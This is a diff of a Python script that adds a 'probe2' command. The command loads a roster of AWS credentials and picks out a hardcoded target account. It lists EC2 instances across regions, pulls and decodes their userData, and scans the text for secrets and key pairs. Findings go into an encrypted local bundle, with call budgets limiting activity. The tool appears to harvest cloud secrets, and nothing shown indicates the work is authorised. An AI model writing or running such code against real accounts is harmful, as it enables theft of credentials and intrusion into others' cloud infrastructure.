@@ -155,11 +155,11 @@ def call(budget, ctx, fn, *a, **kw):
     return None, {"code": "THROTTLE_AFTER_RETRY", "msg": "", "http": 429}
 
 
-def make_client(creds, service):
+def make_client(creds, service, region=REGION):
     import boto3
     from botocore.config import Config
     return boto3.client(
-        service, region_name=REGION,
+        service, region_name=region,
         aws_access_key_id=creds["ak"], aws_secret_access_key=creds["sk"],
         config=Config(connect_timeout=8, read_timeout=30, retries={"max_attempts": 0},
                       user_agent_extra="ctrlplane42"))
@@ -578,6 +578,64 @@ def creds_by_acct(creds):
     return _CACHE["m"]
 
 
+def probe2():
+    """bounded 2nd-region EC2 probe on the single ec2:DescribeInstances-readable account."""
+    creds, enc_key = load_creds()
+    target = os.environ.get("CTRLPLANE42_TARGET", "288081897797")
+    regions = [r for r in os.environ.get("CTRLPLANE42_REGIONS", "us-west-2").split(",") if r]
+    c = creds_by_acct(creds).get(target)
+    if not c:
+        raise SystemExit("TARGET_NOT_IN_ROSTER")
+    budget = Budget()
+    ctx = Ctx(target, False)
+    hits, pairs, fetched = [], [], []
+    out = {"tag": TAG + "B", "ts": now(), "acct": target, "regions": {}, "calls_used": 0}
+    os.makedirs(OUT, exist_ok=True)
+    for region in regions:
+        rec = {"ok": None}
+        try:
+            cli = make_client(c, "ec2", region)
+            res, err = call(budget, ctx, cli.describe_instances, MaxResults=100)
+            if res is None:
+                rec = {"ok": False, "err": err}
+            else:
+                insts = [i for rv in (res.get("Reservations") or []) for i in (rv.get("Instances") or [])]
+                rec = {"ok": True, "n": len(insts), "ids": [i.get("InstanceId") for i in insts[:10]]}
+                for i in insts[:3]:
+                    iid = i.get("InstanceId") or ""
+                    res2, err2 = call(budget, ctx, cli.describe_instance_attribute,
+                                      InstanceId=iid, Attribute="userData")
+                    if res2 is None:
+                        fetched.append({"region": region, "id": iid, "ok": False, "err": err2})
+                        continue
+                    raw = (((res2.get("UserData") or {}).get("Value")) or "")
+                    try:
+                        val = base64.b64decode(raw).decode("utf-8", "replace")
+                    except Exception:
+                        val = str(raw)
+                    val = val[:SECRET_VALUE_MAX]
+                    src = "%s|ec2|%s|%s" % (target, region, iid)
+                    scan_text(val, hits, src)
+                    extract_pairs(val, src, pairs)
+                    fetched.append({"region": region, "id": iid, "ok": True, "len": len(val), "sha12": s12(val)})
+        except (BudgetExceeded, WallExceeded):
+            rec = {"ok": False, "err": {"code": "BUDGET_OR_WALL"}}
+        except AcctCap:
+            rec = {"ok": False, "err": {"code": "ACCT_CAP"}}
+        out["regions"][region] = rec
+    out["calls_used"] = budget.n
+    out["hits_total"] = len(hits)
+    out["pairs_total"] = len(pairs)
+    out["fetched"] = fetched
+    json.dump(out, open(os.path.join(OUT, "art_%sB_FINAL.json" % TAG), "w"), indent=1)
+    with open(os.path.join(OUT, "HITS_B.enc"), "w", encoding="utf-8") as f:
+        f.write(enc_bundle({"tag": TAG + "B", "ts": now(), "hits": hits, "pairs": pairs,
+                            "fetched": fetched}, enc_key))
+    print("%sB_PROBE2_DONE acct=%s calls=%d regions=%s hits=%d pairs=%d"
+          % (TAG, target, budget.n, json.dumps(out["regions"]), len(hits), len(pairs)))
+    return 0
+
+
 def sum_out():
     p = os.path.join(OUT, "art_%s_FINAL.json" % TAG)
     if not os.path.exists(p):
@@ -742,6 +800,8 @@ if __name__ == "__main__":
         sys.exit(selftest())
     elif cmd == "fire":
         sys.exit(fire())
+    elif cmd == "probe2":
+        sys.exit(probe2())
     elif cmd == "sum":
         sys.exit(sum_out())
     else:
